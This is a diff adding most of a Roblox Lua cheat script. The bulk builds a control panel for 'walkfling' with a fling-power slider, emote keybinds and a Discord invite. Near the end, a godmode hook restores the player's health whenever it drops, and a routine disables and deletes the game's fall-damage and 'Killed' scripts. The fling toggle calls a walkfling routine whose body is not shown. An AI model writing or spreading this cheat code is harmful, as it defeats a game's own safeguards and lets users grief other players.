+    keybindTab.BackgroundTransparency = 1
+    keybindTab.Font = Enum.Font.SourceSansBold
+    keybindTab.TextColor3 = COLORS.Inactive
+    keybindTab.Size = UDim2.new(0, 126, 0, 32)
+    keybindTab.Position = UDim2.new(0, 122, 0, 0)
+    keybindTab.Text = "Keybind Settings"
+    keybindTab.AutoButtonColor = false
+    keybindTab.AutoLocalize = false
+
+    local headerLine = Instance.new("Frame", header)
+    headerLine.ZIndex = 3
+    headerLine.BorderSizePixel = 0
+    headerLine.BackgroundColor3 = COLORS.Grey
+    headerLine.Size = UDim2.new(0, 248, 0, 2)
+    headerLine.Position = UDim2.new(0, 0, 0, 32)
+
+    local slideContainer = Instance.new("Frame", panel)
+    slideContainer.Name = "SlideContainer"
+    slideContainer.BackgroundTransparency = 1
+    slideContainer.BorderSizePixel = 0
+    slideContainer.Size = UDim2.new(0, 496, 0, 124)
+    slideContainer.Position = UDim2.new(0, 0, 0, 34)
+    slideContainer.ZIndex = 2
+
+    -- Fling Settings 使用 ScrollingFrame 以容納新增的 Lock Buttons 開關
+    local flingContent = Instance.new("ScrollingFrame", slideContainer)
+    flingContent.Name = "FlingContent"
+    flingContent.BackgroundTransparency = 1
+    flingContent.BorderSizePixel = 0
+    flingContent.Size = UDim2.new(0, 248, 1, 0)
+    flingContent.ZIndex = 2
+    flingContent.ScrollBarThickness = 0
+    flingContent.CanvasSize = UDim2.new(0, 0, 0, 148)
+    flingContent.ScrollingDirection = Enum.ScrollingDirection.Y
+    flingContent.ElasticBehavior = Enum.ElasticBehavior.Never
+    flingContent.ClipsDescendants = true
+
+    local powerLabel = Instance.new("TextLabel", flingContent)
+    powerLabel.ZIndex = 3
+    powerLabel.BackgroundTransparency = 1
+    powerLabel.BorderSizePixel = 0
+    powerLabel.Size = UDim2.new(0, 180, 0, 20)
+    powerLabel.Position = UDim2.new(0, 14, 0, 8)
+    powerLabel.Font = Enum.Font.SourceSansBold
+    powerLabel.TextSize = 15
+    powerLabel.TextColor3 = COLORS.TextWhite
+    powerLabel.TextXAlignment = Enum.TextXAlignment.Left
+    powerLabel.Text = "Fling Power"
+    powerLabel.AutoLocalize = false
+
+    local powerValue = Instance.new("TextLabel", flingContent)
+    powerValue.ZIndex = 3
+    powerValue.BackgroundTransparency = 1
+    powerValue.BorderSizePixel = 0
+    powerValue.Size = UDim2.new(0, 50, 0, 20)
+    powerValue.Position = UDim2.new(0, 184, 0, 8)
+    powerValue.Font = Enum.Font.SourceSansBold
+    powerValue.TextSize = 15
+    powerValue.TextColor3 = COLORS.TextWhite
+    powerValue.TextXAlignment = Enum.TextXAlignment.Right
+    powerValue.Text = tostring(flingPower)
+    powerValue.AutoLocalize = false
+
+    local sliderTrack = Instance.new("Frame", flingContent)
+    sliderTrack.ZIndex = 3
+    sliderTrack.BorderSizePixel = 0
+    sliderTrack.BackgroundColor3 = COLORS.Grey
+    sliderTrack.Size = UDim2.new(0, 220, 0, 6)
+    sliderTrack.Position = UDim2.new(0, 14, 0, 32)
+    Instance.new("UICorner", sliderTrack).CornerRadius = UDim.new(1, 0)
+
+    local sliderFill = Instance.new("Frame", sliderTrack)
+    sliderFill.ZIndex = 4
+    sliderFill.BorderSizePixel = 0
+    sliderFill.BackgroundColor3 = COLORS.Accent
+    sliderFill.Size = UDim2.new(SETTINGS.sliderRatio, 0, 1, 0)
+    Instance.new("UICorner", sliderFill).CornerRadius = UDim.new(1, 0)
+
+    local sliderKnob = Instance.new("Frame", sliderTrack)
+    sliderKnob.ZIndex = 5
+    sliderKnob.BorderSizePixel = 0
+    sliderKnob.BackgroundColor3 = COLORS.TextWhite
+    sliderKnob.Size = UDim2.new(0, 14, 0, 14)
+    sliderKnob.Position = UDim2.new(SETTINGS.sliderRatio, -7, 0.5, -7)
+    Instance.new("UICorner", sliderKnob).CornerRadius = UDim.new(1, 0)
+
+    local flingToggleLabel = Instance.new("TextLabel", flingContent)
+    flingToggleLabel.ZIndex = 3
+    flingToggleLabel.BackgroundTransparency = 1
+    flingToggleLabel.BorderSizePixel = 0
+    flingToggleLabel.Size = UDim2.new(0, 160, 0, 20)
+    flingToggleLabel.Position = UDim2.new(0, 14, 0, 48)
+    flingToggleLabel.Font = Enum.Font.SourceSansBold
+    flingToggleLabel.TextSize = 15
+    flingToggleLabel.TextColor3 = COLORS.TextWhite
+    flingToggleLabel.TextXAlignment = Enum.TextXAlignment.Left
+    flingToggleLabel.Text = "Fling"
+    flingToggleLabel.AutoLocalize = false
+
+    local toggleTrack = Instance.new("Frame", flingContent)
+    toggleTrack.ZIndex = 3
+    toggleTrack.BorderSizePixel = 0
+    toggleTrack.BackgroundColor3 = COLORS.Grey
+    toggleTrack.Size = UDim2.new(0, 40, 0, 20)
+    toggleTrack.Position = UDim2.new(0, 194, 0, 48)
+    Instance.new("UICorner", toggleTrack).CornerRadius = UDim.new(1, 0)
+
+    local toggleKnob = Instance.new("Frame", toggleTrack)
+    toggleKnob.ZIndex = 4
+    toggleKnob.BorderSizePixel = 0
+    toggleKnob.BackgroundColor3 = COLORS.TextWhite
+    toggleKnob.Size = UDim2.new(0, 16, 0, 16)
+    toggleKnob.Position = UDim2.new(1, -18, 0.5, -8)
+    Instance.new("UICorner", toggleKnob).CornerRadius = UDim.new(1, 0)
+
+    -- Emote Only 開關
+    local emoteOnlyLabel = Instance.new("TextLabel", flingContent)
+    emoteOnlyLabel.ZIndex = 3
+    emoteOnlyLabel.BackgroundTransparency = 1
+    emoteOnlyLabel.BorderSizePixel = 0
+    emoteOnlyLabel.Size = UDim2.new(0, 168, 0, 20)
+    emoteOnlyLabel.Position = UDim2.new(0, 14, 0, 72)
+    emoteOnlyLabel.Font = Enum.Font.SourceSansBold
+    emoteOnlyLabel.TextSize = 14
+    emoteOnlyLabel.TextColor3 = COLORS.TextWhite
+    emoteOnlyLabel.TextXAlignment = Enum.TextXAlignment.Left
+    emoteOnlyLabel.Text = "Emote Only Fling"
+    emoteOnlyLabel.AutoLocalize = false
+
+    local emoteOnlyTrack = Instance.new("Frame", flingContent)
+    emoteOnlyTrack.ZIndex = 3
+    emoteOnlyTrack.BorderSizePixel = 0
+    emoteOnlyTrack.BackgroundColor3 = COLORS.Grey
+    emoteOnlyTrack.Size = UDim2.new(0, 40, 0, 20)
+    emoteOnlyTrack.Position = UDim2.new(0, 194, 0, 72)
+    Instance.new("UICorner", emoteOnlyTrack).CornerRadius = UDim.new(1, 0)
+
+    local emoteOnlyKnob = Instance.new("Frame", emoteOnlyTrack)
+    emoteOnlyKnob.ZIndex = 4
+    emoteOnlyKnob.BorderSizePixel = 0
+    emoteOnlyKnob.BackgroundColor3 = COLORS.TextWhite
+    emoteOnlyKnob.Size = UDim2.new(0, 16, 0, 16)
+    emoteOnlyKnob.Position = UDim2.new(1, -18, 0.5, -8)
+    Instance.new("UICorner", emoteOnlyKnob).CornerRadius = UDim.new(1, 0)
+
+    -- 新增：Lock Buttons 開關（鎖定 6 顆動作按鈕位置）
+    local lockButtonsLabel = Instance.new("TextLabel", flingContent)
+    lockButtonsLabel.ZIndex = 3
+    lockButtonsLabel.BackgroundTransparency = 1
+    lockButtonsLabel.BorderSizePixel = 0
+    lockButtonsLabel.Size = UDim2.new(0, 168, 0, 20)
+    lockButtonsLabel.Position = UDim2.new(0, 14, 0, 96)
+    lockButtonsLabel.Font = Enum.Font.SourceSansBold
+    lockButtonsLabel.TextSize = 14
+    lockButtonsLabel.TextColor3 = COLORS.TextWhite
+    lockButtonsLabel.TextXAlignment = Enum.TextXAlignment.Left
+    lockButtonsLabel.Text = "Lock Buttons"
+    lockButtonsLabel.AutoLocalize = false
+
+    local lockButtonsTrack = Instance.new("Frame", flingContent)
+    lockButtonsTrack.ZIndex = 3
+    lockButtonsTrack.BorderSizePixel = 0
+    lockButtonsTrack.BackgroundColor3 = COLORS.Grey
+    lockButtonsTrack.Size = UDim2.new(0, 40, 0, 20)
+    lockButtonsTrack.Position = UDim2.new(0, 194, 0, 96)
+    Instance.new("UICorner", lockButtonsTrack).CornerRadius = UDim.new(1, 0)
+
+    local lockButtonsKnob = Instance.new("Frame", lockButtonsTrack)
+    lockButtonsKnob.ZIndex = 4
+    lockButtonsKnob.BorderSizePixel = 0
+    lockButtonsKnob.BackgroundColor3 = COLORS.Inactive
+    lockButtonsKnob.Size = UDim2.new(0, 16, 0, 16)
+    lockButtonsKnob.Position = UDim2.new(0, 2, 0.5, -8)
+    Instance.new("UICorner", lockButtonsKnob).CornerRadius = UDim.new(1, 0)
+
+    local discordLabel = Instance.new("TextLabel", flingContent)
+    discordLabel.ZIndex = 3
+    discordLabel.BackgroundTransparency = 1
+    discordLabel.BorderSizePixel = 0
+    discordLabel.Size = UDim2.new(0, 220, 0, 18)
+    discordLabel.Position = UDim2.new(0, 14, 0, 122)
+    discordLabel.Font = Enum.Font.SourceSansBold
+    discordLabel.TextSize = 15
+    discordLabel.TextColor3 = COLORS.Inactive
+    discordLabel.TextXAlignment = Enum.TextXAlignment.Center
+    discordLabel.Text = "discord.gg/uwustudios"
+    discordLabel.AutoLocalize = false
+
+    local buttonContent = Instance.new("ScrollingFrame", slideContainer)
+    buttonContent.Name = "ButtonContent"
+    buttonContent.BackgroundTransparency = 1
+    buttonContent.BorderSizePixel = 0
+    buttonContent.Size = UDim2.new(0, 248, 0, 110)
+    buttonContent.Position = UDim2.new(0, 248, 0, 0)
+    buttonContent.ZIndex = 2
+    buttonContent.ScrollBarThickness = 0
+    buttonContent.CanvasSize = UDim2.new(0, 0, 0, 185)
+    buttonContent.ScrollingDirection = Enum.ScrollingDirection.Y
+    buttonContent.ElasticBehavior = Enum.ElasticBehavior.Never
+    buttonContent.ClipsDescendants = true
+
+    local KEY_NAMES = {
+        LeftShift = "LShift", RightShift = "RShift",
+        LeftControl = "LCtrl", RightControl = "RCtrl",
+        LeftAlt = "LAlt", RightAlt = "RAlt",
+        Return = "Enter", BackSpace = "Bksp", Space = "Space",
+        Escape = "Esc", CapsLock = "Caps", Tab = "Tab",
+        Delete = "Del", Insert = "Ins", Home = "Home", End = "End",
+        PageUp = "PgUp", PageDown = "PgDn",
+        Up = "Up", Down = "Down", Left = "Left", Right = "Right",
+        F1 = "F1", F2 = "F2", F3 = "F3", F4 = "F4", F5 = "F5", F6 = "F6",
+        F7 = "F7", F8 = "F8", F9 = "F9", F10 = "F10", F11 = "F11", F12 = "F12",
+    }
+
+    local keybindRows = {}
+    local listeningIndex = nil
+    local listenConn = nil
+
+    local function keyCodeFromName(name)
+        if not name or name == "None" then return nil end
+        local ok, res = pcall(function()
+            return Enum.KeyCode[name]
+        end)
+        if ok and res then
+            return res
+        end
+        return nil
+    end
+
+    local function refreshRowButton(row)
+        local name = row.keyCode and (KEY_NAMES[row.keyCode.Name] or row.keyCode.Name) or "SET"
+        row.button.Text = name
+        row.button.TextColor3 = row.keyCode and COLORS.TextWhite or COLORS.Inactive
+    end
+
+    local function stopListening(restore)
+        if listenConn then
+            listenConn:Disconnect()
+            listenConn = nil
+        end
+        if restore and listeningIndex and keybindRows[listeningIndex] then
+            refreshRowButton(keybindRows[listeningIndex])
+        end
+        listeningIndex = nil
+    end
+
+    local function startListening(i, button)
+        stopListening(true)
+        listeningIndex = i
+        button.Text = ""
+        button.TextColor3 = COLORS.TextWhite
+
+        listenConn = UserInputService.InputBegan:Connect(function(input)
+            if listeningIndex ~= i then return end
+
+            if input.UserInputType == Enum.UserInputType.Keyboard then
+                task.delay(0.2, function()
+                    if listeningIndex ~= i then return end
+                    local keyName = input.KeyCode.Name
+                    keybindRows[i].keyCode = input.KeyCode
+                    keybindRows[i].button.Text = KEY_NAMES[keyName] or keyName
+                    keybindRows[i].button.TextColor3 = COLORS.TextWhite
+                    SETTINGS.keybinds[i] = keyName
+                    saveSettings()
+                    stopListening(false)
+                end)
+            elseif input.UserInputType == Enum.UserInputType.MouseButton2 then
+                keybindRows[i].keyCode = nil
+                SETTINGS.keybinds[i] = "None"
+                saveSettings()
+                stopListening(false)
+                keybindRows[i].button.Text = "SET"
+                keybindRows[i].button.TextColor3 = COLORS.Inactive
+            elseif input.UserInputType == Enum.UserInputType.MouseButton1
+                or input.UserInputType == Enum.UserInputType.Touch then
+                stopListening(true)
+            end
+        end)
+    end
+
+    local EMOTE_NAMES = {"Drop Kick", "TSB Punch", "Upper Cut", "One Punch", "One Slap", "Spin Kick"}
+
+    for i, emoteName in ipairs(EMOTE_NAMES) do
+        local y = 14 + (i - 1) * 30
+
+        local rowLabel = Instance.new("TextLabel", buttonContent)
+        rowLabel.ZIndex = 3
+        rowLabel.BackgroundTransparency = 1
+        rowLabel.BorderSizePixel = 0
+        rowLabel.Size = UDim2.new(0, 160, 0, 20)
+        rowLabel.Position = UDim2.new(0, 14, 0, y)
+        rowLabel.Font = Enum.Font.SourceSansBold
+        rowLabel.TextSize = 15
+        rowLabel.TextColor3 = COLORS.TextWhite
+        rowLabel.TextXAlignment = Enum.TextXAlignment.Left
+        rowLabel.Text = emoteName
+        rowLabel.AutoLocalize = false
+
+        local setFrame = Instance.new("Frame", buttonContent)
+        setFrame.ZIndex = 3
+        setFrame.BorderSizePixel = 0
+        setFrame.BackgroundColor3 = COLORS.Grey
+        setFrame.Size = UDim2.new(0, 60, 0, 22)
+        setFrame.Position = UDim2.new(0, 174, 0, y - 1)
+        Instance.new("UICorner", setFrame).CornerRadius = UDim.new(0, 6)
+
+        local setButton = Instance.new("TextButton", setFrame)
+        setButton.ZIndex = 4
+        setButton.BorderSizePixel = 0
+        setButton.BackgroundTransparency = 1
+        setButton.Size = UDim2.new(1, 0, 1, 0)
+        setButton.Font = Enum.Font.SourceSansBold
+        setButton.TextSize = 13
+        setButton.TextColor3 = COLORS.Inactive
+        setButton.Text = "SET"
+        setButton.AutoButtonColor = false
+        setButton.AutoLocalize = false
+
+        keybindRows[i] = {
+            keyCode = keyCodeFromName(SETTINGS.keybinds[i]),
+            button = setButton,
+        }
+        refreshRowButton(keybindRows[i])
+
+        setButton.MouseButton1Click:Connect(function()
+            startListening(i, setButton)
+        end)
+    end
+
+    UserInputService.InputBegan:Connect(function(input, gameProcessed)
+        if gameProcessed then return end
+        if input.UserInputType ~= Enum.UserInputType.Keyboard then return end
+        if listeningIndex ~= nil then return end
+        for i, row in pairs(keybindRows) do
+            if row.keyCode and input.KeyCode == row.keyCode then
+                playEmote(EMOTES[i])
+            end
+        end
+    end)
+
+    local tabBusy = false
+    local TWEEN_TAB = TweenInfo.new(0.32, Enum.EasingStyle.Quint, Enum.EasingDirection.Out)
+
+    local function switchTab(which)
+        if tabBusy then return end
+        tabBusy = true
+        if which == "fling" then
+            TweenService:Create(slideContainer, TWEEN_TAB, {
+                Position = UDim2.new(0, 0, 0, 34),
+            }):Play()
+            TweenService:Create(tabIndicator, TWEEN_TAB, {
+                Size = UDim2.new(0, 120, 0, 2),
+                Position = UDim2.new(0, 0, 1, -2),
+            }):Play()
+            flingTab.TextColor3 = COLORS.TextWhite
+            keybindTab.TextColor3 = COLORS.Inactive
+        else
+            TweenService:Create(slideContainer, TWEEN_TAB, {
+                Position = UDim2.new(0, -248, 0, 34),
+            }):Play()
+            TweenService:Create(tabIndicator, TWEEN_TAB, {
+                Size = UDim2.new(0, 128, 0, 2),
+                Position = UDim2.new(0, 122, 1, -2),
+            }):Play()
+            flingTab.TextColor3 = COLORS.Inactive
+            keybindTab.TextColor3 = COLORS.TextWhite
+        end
+        task.delay(TWEEN_TAB.Time, function()
+            tabBusy = false
+        end)
+    end
+
+    flingTab.MouseButton1Click:Connect(function() switchTab("fling") end)
+    keybindTab.MouseButton1Click:Connect(function() switchTab("keybind") end)
+
+    local sliderRatio = math.clamp(tonumber(SETTINGS.sliderRatio) or 0.15, 0, 1)
+    local sliderDragging = false
+    local sliderDragInput = nil
+    local sliderDragThread = nil
+
+    local function updateSliderVisual(ratio)
+        TweenService:Create(sliderFill, TweenInfo.new(0.1, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+            Size = UDim2.new(ratio, 0, 1, 0),
+        }):Play()
+        TweenService:Create(sliderKnob, TweenInfo.new(0.1, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+            Position = UDim2.new(ratio, -7, 0.5, -7),
+        }):Play()
+    end
+
+    local function sliderMin()
+        return IS_TARGET_PLACE and 1 or 0
+    end
+
+    local function updateSliderFromX(x)
+        local ratio = math.clamp((x - sliderTrack.AbsolutePosition.X) / sliderTrack.AbsoluteSize.X, 0, 1)
+        sliderRatio = ratio
+        local minV = sliderMin()
+        flingPower = math.floor(minV + ratio * (1000 - minV))
+        powerValue.Text = tostring(flingPower)
+        updateSliderVisual(ratio)
+    end
+
+    local function commitSlider()
+        local minV = sliderMin()
+        flingPower = math.floor(minV + sliderRatio * (1000 - minV))
+        SETTINGS.sliderRatio = sliderRatio
+        SETTINGS.flingPower = flingPower
+        saveSettings()
+    end
+
+    local sliderHit = Instance.new("ImageButton", flingContent)
+    sliderHit.BackgroundTransparency = 1
+    sliderHit.ImageTransparency = 1
+    sliderHit.Image = ""
+    sliderHit.BorderSizePixel = 0
+    sliderHit.ZIndex = 6
+    sliderHit.Size = UDim2.new(0, 220, 0, 28)
+    sliderHit.Position = UDim2.new(0, 14, 0, 20)
+
+    sliderHit.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1
+            or input.UserInputType == Enum.UserInputType.Touch then
+            sliderDragThread = task.delay(0, function()
+                sliderDragging = true
+                sliderDragInput = input
+                updateSliderFromX(input.Position.X)
+            end)
+        end
+    end)
+
+    local TWEEN_KNOB = TweenInfo.new(0.25, Enum.EasingStyle.Quad, Enum.EasingDirection.Out, 0, false, 0)
+
+    local function setFlingEnabled(on)
+        flingEnabled = on
+        TweenService:Create(toggleKnob, TWEEN_KNOB, {
+            BackgroundColor3 = on and COLORS.TextWhite or COLORS.Inactive,
+            Position = on and UDim2.new(1, -18, 0.5, -8) or UDim2.new(0, 2, 0.5, -8),
+        }):Play()
+        if on then
+            startWalkfling()
+        else
+            stopWalkfling()
+        end
+    end
+
+    local toggleHit = Instance.new("ImageButton", toggleTrack)
+    toggleHit.BackgroundTransparency = 1
+    toggleHit.ImageTransparency = 1
+    toggleHit.Image = ""
+    toggleHit.Size = UDim2.new(1, 0, 1, 0)
+    toggleHit.ZIndex = 5
+
+    toggleHit.Activated:Connect(function()
+        if sliderDragging then return end
+        setFlingEnabled(not flingEnabled)
+    end)
+
+    local function setEmoteOnlyEnabled(on)
+        SETTINGS.flingOnEmoteOnly = on and true or false
+        if not SETTINGS.flingOnEmoteOnly then
+            emoteFlingToken += 1
+            emoteFlingUntil = 0
+        end
+        TweenService:Create(emoteOnlyKnob, TWEEN_KNOB, {
+            BackgroundColor3 = SETTINGS.flingOnEmoteOnly and COLORS.TextWhite or COLORS.Inactive,
+            Position = SETTINGS.flingOnEmoteOnly and UDim2.new(1, -18, 0.5, -8) or UDim2.new(0, 2, 0.5, -8),
+        }):Play()
+        saveSettings()
+    end
+
+    local emoteOnlyHit = Instance.new("ImageButton", emoteOnlyTrack)
+    emoteOnlyHit.BackgroundTransparency = 1
+    emoteOnlyHit.ImageTransparency = 1
+    emoteOnlyHit.Image = ""
+    emoteOnlyHit.Size = UDim2.new(1, 0, 1, 0)
+    emoteOnlyHit.ZIndex = 5
+
+    emoteOnlyHit.Activated:Connect(function()
+        if sliderDragging then return end
+        setEmoteOnlyEnabled(not SETTINGS.flingOnEmoteOnly)
+    end)
+
+    local function applyLockButtons(on)
+        SETTINGS.lockButtons = on and true or false
+        for _, btn in ipairs(actionButtons) do
+            if btn and btn.Parent then
+                btn.Draggable = not SETTINGS.lockButtons
+            end
+        end
+        TweenService:Create(lockButtonsKnob, TWEEN_KNOB, {
+            BackgroundColor3 = SETTINGS.lockButtons and COLORS.TextWhite or COLORS.Inactive,
+            Position = SETTINGS.lockButtons and UDim2.new(1, -18, 0.5, -8) or UDim2.new(0, 2, 0.5, -8),
+        }):Play()
+        saveSettings()
+    end
+
+    local lockButtonsHit = Instance.new("ImageButton", lockButtonsTrack)
+    lockButtonsHit.BackgroundTransparency = 1
+    lockButtonsHit.ImageTransparency = 1
+    lockButtonsHit.Image = ""
+    lockButtonsHit.Size = UDim2.new(1, 0, 1, 0)
+    lockButtonsHit.ZIndex = 5
+
+    lockButtonsHit.Activated:Connect(function()
+        if sliderDragging then return end
+        applyLockButtons(not SETTINGS.lockButtons)
+    end)
+
+    task.defer(function()
+        powerValue.Text = tostring(flingPower)
+        updateSliderVisual(sliderRatio)
+        setEmoteOnlyEnabled(SETTINGS.flingOnEmoteOnly)
+        applyLockButtons(SETTINGS.lockButtons)
+    end)
+    switchTab("fling")
+
+    local iconButton = Instance.new("TextButton", ui)
+    iconButton.ZIndex = 20
+    iconButton.BorderSizePixel = 0
+    iconButton.BackgroundColor3 = COLORS.PanelBg
+    iconButton.BackgroundTransparency = 0
+    iconButton.Size = UDim2.new(0, 42, 0, 42)
+    iconButton.AnchorPoint = Vector2.new(0.5, 0.5)
+    iconButton.Text = ""
+    iconButton.AutoButtonColor = false
+    Instance.new("UICorner", iconButton).CornerRadius = UDim.new(0, 10)
+
+    local iconArt = Instance.new("Frame", iconButton)
+    iconArt.Size = UDim2.new(0, 30, 0, 30)
+    iconArt.Position = UDim2.new(0.5, 0, 0.5, 0)
+    iconArt.AnchorPoint = Vector2.new(0.5, 0.5)
+    iconArt.BackgroundTransparency = 1
+
+    for _, angle in ipairs({0, 60, 120}) do
+        local bar = Instance.new("Frame", iconArt)
+        bar.Size = UDim2.new(0, 9, 0, 30)
+        bar.Position = UDim2.new(0.5, -4, 0.5, -15)
+        bar.Rotation = angle
+        bar.BackgroundColor3 = COLORS.TextWhite
+        bar.BorderSizePixel = 0
+        Instance.new("UICorner", bar).CornerRadius = UDim.new(0, 3)
+    end
+
+    local iconRing = Instance.new("Frame", iconArt)
+    iconRing.Size = UDim2.new(0, 22, 0, 22)
+    iconRing.Position = UDim2.new(0.5, -11, 0.5, -11)
+    iconRing.BackgroundColor3 = COLORS.TextWhite
+    iconRing.BorderSizePixel = 0
+    Instance.new("UICorner", iconRing).CornerRadius = UDim.new(1, 0)
+
+    local iconCenter = Instance.new("Frame", iconArt)
+    iconCenter.Size = UDim2.new(0, 11, 0, 11)
+    iconCenter.Position = UDim2.new(0.5, -5, 0.5, -5)
+    iconCenter.BackgroundColor3 = COLORS.PanelBg
+    iconCenter.BorderSizePixel = 0
+    Instance.new("UICorner", iconCenter).CornerRadius = UDim.new(1, 0)
+
+    local PANEL_OPEN_POS  = UDim2.new(0.5, 0, 0.5, 0)
+    local PANEL_CLOSE_POS = UDim2.new(0.5, 0, 1.5, 0)
+    local panelOpen = false
+    local iconDragging = false
+    local iconDragStart = nil
+    local iconStartPos = nil
+
+    iconButton.Position = UDim2.new(0.5, 0, -0.2, 0)
+    task.delay(2.4, function()
+        TweenService:Create(iconButton, TweenInfo.new(0.7, Enum.EasingStyle.Cubic, Enum.EasingDirection.Out), {
+            Position = UDim2.new(0.5, 0, 0.05, 28),
+        }):Play()
+    end)
+
+    iconButton.MouseButton1Click:Connect(function()
+        if iconDragging then return end
+        panelOpen = not panelOpen
+        if panelOpen then
+            panel.Position = PANEL_OPEN_POS
+            panel.Visible = true
+        else
+            panel.Visible = false
+            panel.Position = PANEL_CLOSE_POS
+        end
+    end)
+
+    iconButton.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1
+            or input.UserInputType == Enum.UserInputType.Touch then
+            iconDragStart = Vector2.new(input.Position.X, input.Position.Y)
+            iconStartPos = iconButton.Position
+            iconDragging = false
+        end
+    end)
+
+    UserInputService.InputChanged:Connect(function(input)
+        if iconDragStart
+            and (input.UserInputType == Enum.UserInputType.MouseMovement
+                or input.UserInputType == Enum.UserInputType.Touch) then
+            local delta = Vector2.new(input.Position.X, input.Position.Y) - iconDragStart
+            if delta.Magnitude > 4 then
+                iconDragging = true
+            end
+            if iconDragging then
+                iconButton.Position = UDim2.new(
+                    iconStartPos.X.Scale, iconStartPos.X.Offset + delta.X,
+                    iconStartPos.Y.Scale, iconStartPos.Y.Offset + delta.Y
+                )
+            end
+        end
+
+        if sliderDragging
+            and (input.UserInputType == Enum.UserInputType.MouseMovement
+                or input.UserInputType == Enum.UserInputType.Touch) then
+            updateSliderFromX(input.Position.X)
+        end
+    end)
+
+    UserInputService.InputEnded:Connect(function(input)
+        if sliderDragThread then
+            task.cancel(sliderDragThread)
+            sliderDragThread = nil
+        end
+        if sliderDragInput and input == sliderDragInput then
+            sliderDragging = false
+            sliderDragInput = nil
+            commitSlider()
+        end
+
+        if input.UserInputType == Enum.UserInputType.MouseButton1
+            or input.UserInputType == Enum.UserInputType.Touch then
+            iconDragStart = nil
+            iconDragging = false
+        end
+    end)
+
+    local function hookGodmode(character)
+        if not IS_TARGET_PLACE then return end
+        local humanoid = character:FindFirstChildOfClass("Humanoid")
+        if not humanoid then return end
+        pcall(function()
+            humanoid.BreakJointsOnDeath = false
+        end)
+        humanoid.HealthChanged:Connect(function(health)
+            if not IS_TARGET_PLACE then return end
+            if health < humanoid.MaxHealth then
+                humanoid.Health = humanoid.MaxHealth
+            end
+        end)
+    end
+
+    local function stripFallDamage(character)
+        local function handleChild(child)
+            if child.Name == "FallDamage" or child.Name == "FallDamageScript" or child.Name == "Killed" then
+                if child:IsA("LocalScript") or child:IsA("Script") then
+                    child.Disabled = true
+                end
+                task.delay(0, function()
+                    pcall(function() child:Destroy() end)
+                end)
+            end
+        end
+        character.ChildAdded:Connect(handleChild)
+        for _, child in ipairs(character:GetChildren()) do
+            handleChild(child)
+        end
+    end
+
+    local function onCharacterAdded(character)
+        activeTracks = {}
+        stripFallDamage(character)
+        character:WaitForChild("HumanoidRootPart", 5)
+        hookGodmode(character)
+        task.wait(1)
+        stopWalkfling()
+        if flingEnabled then
+            startWalkfling()
+        end
+    end
+
+    localPlayer.CharacterAdded:Connect(onCharacterAdded)
+    if localPlayer.Character then
+        task.spawn(onCharacterAdded, localPlayer.Character)
+    end
+
+    task.spawn(function()
+        if not localPlayer.Character then
+            localPlayer.CharacterAdded:Wait()
+        end
+        task.wait(0.5)
+        if flingEnabled then
+            startWalkfling()
+        end
+    end)
+
+    return ui
+end
+
+showInviteModal(function()
+    buildMainUI()
+end)
